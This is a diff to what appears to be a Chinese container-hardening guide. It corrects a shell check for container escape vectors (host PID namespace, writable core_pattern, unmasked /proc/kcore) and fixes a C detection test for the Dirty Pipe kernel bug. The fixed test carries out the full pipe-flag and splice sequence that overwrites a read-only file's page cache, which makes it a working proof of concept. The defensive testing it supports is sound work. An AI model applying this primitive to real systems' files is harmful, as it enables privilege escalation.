@@ -329,9 +329,11 @@ if readlink -f /proc/1/exe 2>/dev/null | grep -q systemd; then
   hit "/proc/1 是宿主机 systemd（--pid=host）：可读 /proc/1/environ、可 ptrace 宿主机进程"
 elif [ -w /proc/sys/kernel/core_pattern ]; then
   hit "/proc/sys/kernel/core_pattern 可写（当前值：$(cat /proc/sys/kernel/core_pattern)）"
-elif [ "$(stat -Lc '%Hr' /proc/kcore 2>/dev/null)" = "1:3" ]; then
-  # maskedPaths 是把 /dev/null（设备号 1:3）bind-mount 到该路径：不是符号链接，
-  # readlink -f 看不到；真 kcore 是 1:1 的 mem 字符设备，故按设备号判定
+elif [ "$(stat -Lc '%Hr:%Lr' /proc/kcore 2>/dev/null)" = "1:3" ] && [ -c /proc/kcore ]; then
+  # maskedPaths 是把 /dev/null（字符设备 1:3）bind-mount 到该路径：不是符号链接，
+  # readlink -f 看不到。注意 stat 的 %Hr 只给主设备号（/dev/null 为 "1"），必须
+  # %Hr:%Lr 才拼得出 "1:3"（%Hd/%Ld 是所在文件系统的 st_dev，不能用）；真 kcore 是
+  # 1:1 的 mem 字符设备，故按"字符设备 + 设备号"双条件判定。
   ok "PID 命名空间隔离，/proc/sys 只读，/proc/kcore 已掩蔽"
 elif [ -e /proc/kcore ]; then
   hit "/proc/kcore 未被掩蔽"
@@ -412,6 +414,7 @@ done
 #include <err.h>
 #include <fcntl.h>
 #include <stdio.h>
+#include <stdlib.h>
 #include <string.h>
 #include <unistd.h>
 
@@ -433,7 +436,26 @@ int main(void)
     int pfd[2];
     if (pipe(pfd) != 0)
         err(1, "pipe");
-    if (splice(fd, NULL, pfd[1], NULL, 1, 0) != 1)   /* 让管道缓冲指向该页缓存页 */
+
+    /* 先触发 PIPE_BUF_FLAG_CAN_MERGE：写满整管再读空，让后续写落入已排空的槽位。
+     * 若省略这一步，新建管道的槽位 flags 为 0，write 只会落进新匿名页，绝不会被
+     * splice 命中的页缓存页污染——那连未修补的内核都会误报 PATCHED。 */
+    int pipe_sz = fcntl(pfd[1], F_GETPIPE_SZ);
+    if (pipe_sz <= 0)
+        err(1, "F_GETPIPE_SZ");
+    char *drain = calloc(1, pipe_sz);
+    if (!drain)
+        err(1, "calloc");
+    if (write(pfd[1], drain, pipe_sz) != pipe_sz)
+        err(1, "fill pipe");
+    if (read(pfd[0], drain, pipe_sz) != pipe_sz)
+        err(1, "drain pipe");
+    free(drain);
+
+    /* splice 把一页页缓存页挂进管道：偏移 off=1 必须非页对齐（Dirty Pipe 明确不能从
+     * 页边界 0 起写），随后只写 4 字节、绝不跨页边界。 */
+    off_t off = 1;
+    if (splice(fd, &off, pfd[1], NULL, 1, 0) != 1)
         err(1, "splice");
     if (write(pfd[1], "XXXX", 4) != 4)
         warn("write to pipe");              /* 失败也说明不变量守住了 */
@@ -451,7 +473,7 @@ int main(void)
     unlink(TARGET);
 
     printf("回读内容：%.8s\n", buf);
-    if (memcmp(buf, "XXXX", 4) == 0) {
+    if (buf[0] == 'A' && memcmp(buf + 1, "XXXX", 4) == 0) {
         puts("VULNERABLE：只读文件页被污染");
         return 1;
     }
@@ -473,7 +495,7 @@ PATCHED：不变量成立
 exit=0
 ```
 
-在未修补的受影响内核上，第一行会变成 `回读内容：XXXXAAAA`、退出码 1。收尾：`docker rm -f exposed hardened`。
+在未修补的受影响内核上，偏移 1 起的 4 字节被改写，第一行会变成 `回读内容：AXXXXAAA`、退出码 1。收尾：`docker rm -f exposed hardened`。
 
 ## 架构权衡与选型建议
 
